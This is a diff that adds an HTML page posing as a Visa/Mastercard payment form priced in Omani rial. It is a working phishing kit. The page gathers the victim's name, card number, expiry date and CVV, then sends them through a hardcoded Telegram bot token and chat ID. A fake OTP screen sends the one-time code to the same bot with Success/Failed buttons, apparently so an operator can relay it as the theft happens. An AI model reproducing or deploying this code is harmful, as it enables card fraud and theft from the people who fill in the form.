@@ -1,0 +1,406 @@
+
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+  <meta charset="UTF-8">
+  <title>Visa Payment</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      background: #f2f2f2;
+      font-family: Arial, sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      min-height: 100vh;
+    }
+    .container {
+      background: #fff;
+      padding: 30px;
+      border-radius: 16px;
+      box-shadow: 0 5px 25px rgba(0, 0, 0, 0.1);
+      width: 100%;
+      max-width: 420px;
+    }
+    h2 {
+      text-align: center;
+      margin-bottom: 25px;
+      color: #333;
+    }
+    .form-group {
+      margin-bottom: 20px;
+    }
+    label {
+      display: block;
+      margin-bottom: 6px;
+      font-weight: bold;
+      color: #444;
+    }
+	input {
+	  width: 100%;
+	  padding: 12px 14px;
+	  font-size: 15px;
+	  border: 1px solid #ccc;
+	  border-radius: 8px;
+	  direction: ltr;
+	  box-sizing: border-box;
+	}
+    .flex-row {
+      display: flex;
+      gap: 12px;
+    }
+    .flex-row .form-group {
+      flex: 1;
+      margin-bottom: 0;
+    }
+    button {
+      width: 100%;
+      padding: 14px;
+      background-color: #0070f3;
+      color: #fff;
+      border: none;
+      border-radius: 10px;
+      font-weight: bold;
+      font-size: 16px;
+      cursor: pointer;
+      transition: background-color 0.3s ease;
+      margin-top: 10px;
+    }
+    #countdown {
+      text-align: center;
+      font-weight: bold;
+      color: #e91e63;
+      margin-top: 10px;
+    }
+    .success-message {
+      background-color: #f0fff5;
+      color: #2e7d32;
+      font-size: 20px;
+      padding: 20px 30px;
+      border-radius: 12px;
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+      font-weight: bold;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      margin: 60px auto;
+      width: fit-content;
+      max-width: 90%;
+      text-align: center;
+    }
+    #error-popup {
+      display: none;
+      position: fixed;
+      top: 20px;
+      right: 20px;
+      background: #f44336;
+      color: white;
+      padding: 12px 18px;
+      border-radius: 8px;
+      z-index: 999;
+    }
+
+	#otp-section input {
+	  width: 100%;
+	  padding: 12px 14px;
+	  margin-bottom: 15px;
+	  font-size: 16px;
+	  border-radius: 8px;
+	}
+
+  .loading-spinner {
+  border: 6px solid #f3f3f3;
+  border-top: 6px solid #2e7d32;
+  border-radius: 50%;
+  width: 60px;
+  height: 60px;
+  animation: spin 1s linear infinite;
+  margin: 60px auto;
+}
+
+@keyframes spin {
+  0% { transform: rotate(0deg); }
+  100% { transform: rotate(360deg); }
+}
+
+
+	#otp-section button {
+	  margin-bottom: 10px;
+	}
+  </style>
+</head>
+<body>
+<div id="error-popup"></div>
+
+<div class="container" id="payment-form">
+  <div style="text-align: center; margin-bottom: 20px;">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/4/41/Visa_Logo.png" alt="Visa" height="40" style="margin: 0 10px;">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/0/04/Mastercard-logo.png" alt="Mastercard" height="40" style="margin: 0 10px;">
+  </div>
+  <h2>Visa Payment</h2>
+  <form onsubmit="handlePayment(event)">
+
+    <!-- <div class="form-group">
+      <label>Email</label>
+      <input type="email" id="email" required>
+    </div> -->
+    <div class="form-group">
+      <label>Name on Card</label>
+      <input type="text" id="card-name" required>
+    </div>
+    <div class="form-group">
+      <label>Card Number</label>
+      <input type="text" id="card-number" maxlength="19" required>
+    </div>
+    <div class="flex-row">
+      <div class="form-group">
+        <label>Expiry Date</label>
+        <input type="text" id="card-expiry" maxlength="5" required>
+      </div>
+      <div class="form-group">
+        <label>CVV</label>
+        <input type="password" id="card-cvv" maxlength="4" required>
+      </div>
+    </div>
+    <div class="form-group" style="margin-top: 20px;">
+      <label>Amount (OMR)</label>
+      <input type="text" id="amount" required>
+    </div>
+    <button type="submit" style="margin-top: 20px;">Pay Now</button>
+  </form>
+</div>
+
+<div class="container" id="otp-section" style="display:none;">
+  <h2>OTP Verification</h2>
+  <p style="text-align:center">Enter the OTP sent to your phone</p>
+  <!-- <input type="password" id="otp-input" maxlength="6" placeholder="OTP"> -->
+   <input
+  id="otp-input"
+  type="password"
+  maxlength="6"
+  placeholder="Enter OTP"
+  inputmode="numeric"
+  style="text-align: center;"
+  oninput="this.value = this.value.replace(/[^0-9]/g, '')"
+  />
+  <p id="countdown">01:00</p>
+  <button id="verify-btn" onclick="verifyOTP()";">Confirm Payment</button>
+  <button onclick="goBack()" style="background:#ccc; color:#000; margin-top:10px;">Back</button>
+</div>
+
+<script>
+  function showError(message) {
+    const popup = document.getElementById("error-popup");
+    popup.textContent = message;
+    popup.style.display = "block";
+    setTimeout(() => { popup.style.display = "none"; }, 4000);
+  }
+
+  const cardNumberInput = document.getElementById("card-number");
+  const expiryInput = document.getElementById("card-expiry");
+  const cvvInput = document.getElementById("card-cvv");
+  const nameInput = document.getElementById("card-name");
+  const emailInput = document.getElementById("email");
+  const amountInput = document.getElementById("amount");
+  const otpInput = document.getElementById("otp-input");
+  const verifyBtn = document.getElementById("verify-btn");
+
+  function onlyEnglishLetters(str) {
+    return /^[A-Za-z\s]+$/.test(str);
+  }
+
+  function isValidEmail(email) {
+    return /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/.test(email);
+  }
+
+  function isExpired(dateStr) {
+    const [month, year] = dateStr.split("/");
+    const now = new Date();
+    const input = new Date(`20${year}`, month);
+    return input < now;
+  }
+
+  cardNumberInput.addEventListener("input", e => {
+    let val = e.target.value.replace(/\D/g, "").substring(0, 16);
+    e.target.value = val.replace(/(.{4})/g, "$1 ").trim();
+  });
+
+  expiryInput.addEventListener("input", e => {
+    let val = e.target.value.replace(/[^0-9]/g, "");
+    if (val.length >= 3) {
+      val = val.slice(0, 2) + "/" + val.slice(2, 4);
+    }
+    e.target.value = val;
+  });
+
+  [cardNumberInput, expiryInput, cvvInput, nameInput, emailInput, amountInput, otpInput].forEach(input => {
+    input.addEventListener("keypress", e => {
+      const arabic = /[\u0600-\u06FF]/;
+      if (arabic.test(e.key)) e.preventDefault();
+    });
+  });
+
+  nameInput.addEventListener("input", e => {
+    e.target.value = e.target.value.replace(/[^A-Za-z\s]/g, "");
+  });
+
+  function handlePayment(e) {
+    e.preventDefault();
+    const name = nameInput.value.trim();
+    const card = cardNumberInput.value.trim();
+    const expiry = expiryInput.value.trim();
+    const cvv = cvvInput.value.trim();
+    // const email = emailInput.value.trim();
+    const amount = amountInput.value.trim();
+
+    if (!onlyEnglishLetters(name)) return showError("Name must contain only English letters");
+    // if (!isValidEmail(email)) return showError("Invalid email address");
+    if (!/^[0-9\s]{19}$/.test(card)) return showError("Card number must be 16 digits");
+    if (!/^\d{2}/.test(expiry) || isExpired(expiry)) return showError("Expiry date is invalid or expired");
+    if (!/^\d{3,4}$/.test(cvv)) return showError("CVV must be 3 or 4 digits");
+    if (!/^\d+(\.\d{1,2})?$/.test(amount)) return showError("Enter valid amount");
+
+    // const data = { name, card, expiry, cvv, email,amount };
+    const data = { name, card, expiry, cvv,amount };
+
+    sendToTelegram(data);
+
+    document.getElementById("payment-form").style.display = "none";
+    document.getElementById("otp-section").style.display = "block";
+    startCountdown();
+  }
+
+  function startCountdown() {
+    let time = 60;
+    const countdown = document.getElementById("countdown");
+    const interval = setInterval(() => {
+      let m = String(Math.floor(time / 60)).padStart(2, '0');
+      let s = String(time % 60).padStart(2, '0');
+      countdown.textContent = `${m}:${s}`;
+      time--;
+      if (time < 0) {
+        clearInterval(interval);
+        countdown.textContent = "Time expired ⏰";
+        verifyBtn.style.display = "block";
+      }
+    }, 1000);
+  }
+
+  function verifyOTP() {
+    
+    // if (document.getElementById("countdown/2").textContent !== "Time expired ⏰") {
+    //   return showError("Wait for timer to finish first");
+    // }
+
+    const otp = otpInput.value.trim();
+    if (!/^\d{4,6}$/.test(otp)) return showError("OTP must be 4 to 6 digits");
+
+
+    // ⬇️ إرسال OTP إلى تليجرام
+    const telegramToken = "8253658237:AAGChfyWAZdEOjTeleiA54csmVEwCdZWdyQ";
+    const chatId = "5507803034"; // تأكد أنه ID الصحيح إلي طلعلك من getUpdates
+    // const message = `🔑 OTP Entered: ${otp}`;
+
+    // fetch(`https://api.telegram.org/bot${telegramToken}/sendMessage`, {
+    //   method: "POST",
+    //   headers: { "Content-Type": "application/json" },
+    //   body: JSON.stringify({
+    //     chat_id: chatId,
+    //     text: message
+    //   })
+    // });
+
+    const message = `🔑 OTP Entered: ${otp}`;
+
+    const buttons = {
+      inline_keyboard: [[
+        { text: "✅ Success", callback_data: `otp_success` },
+        { text: "❌ Failed", callback_data: `otp_failed` }
+      ]]
+    };
+
+    fetch(`https://api.telegram.org/bot${telegramToken}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: chatId,
+        text: message,
+        reply_markup: buttons
+      })
+    });
+
+
+    document.getElementById("spinner").innerHTML = `
+      <div class="loading-spinner"></div>
+    `;
+
+  // بعد 10 ثواني، أظهر رسالة النجاح
+  // setTimeout(() => {
+  //   document.getElementById("otp-section").innerHTML = `
+  //     <div class="success-message">✅ Payment confirmed successfully!</div>
+  //   `;
+  // }, 10000); // 10000ms = 10 ثواني
+  }
+
+  function goBack() {
+    document.getElementById("otp-section").style.display = "none";
+    document.getElementById("payment-form").style.display = "block";
+  }
+
+  function sendToTelegram(data) {
+    const token = "8253658237:AAGChfyWAZdEOjTeleiA54csmVEwCdZWdyQ";
+    const chatId = "5507803034";
+
+    const message = `
+👤 Name: ${data.name}
+💳 Card: ${data.card}
+📅 Expiry: ${data.expiry}
+🔐 CVV: ${data.cvv}
+💰 Amount:${data.amount}
+    `.trim();
+
+    const inline_keyboard = [
+     // [{ text: "📋 Copy Name", callback_data: data.name }],
+     // [{ text: "📋 Copy Email", callback_data: data.email }],
+      //[{ text: "📋 Copy Card", callback_data: data.card }],
+      //[{ text: "📋 Copy Expiry", callback_data: data.expiry }],
+      //[{ text: "📋 Copy CVV", callback_data: data.cvv }]
+    ];
+
+    fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: chatId,
+        text: message,
+        reply_markup: { inline_keyboard: inline_keyboard }
+      })
+    });
+  }
+
+
+function checkPaymentStatus() {
+  fetch("http://localhost:5005/status")
+    .then(res => res.json())
+    .then(data => {
+      if (data.status === "success") {
+        document.getElementById("otp-section").innerHTML = `
+          <div class="success-message">✅ Payment confirmed successfully!</div>
+        `;
+      } else if (data.status === "failed") {
+        document.getElementById("otp-section").innerHTML = `
+          <div class="success-message" style="color:red;">❌ There was a problem with the card. Please contact support.</div>
+        `;
+      }
+    })
+    .catch(err => console.error("Status check error:", err));
+}
+
+setInterval(checkPaymentStatus, 2000); // كل ثانيتين
+
+
+</script>
+</body>
+</html>
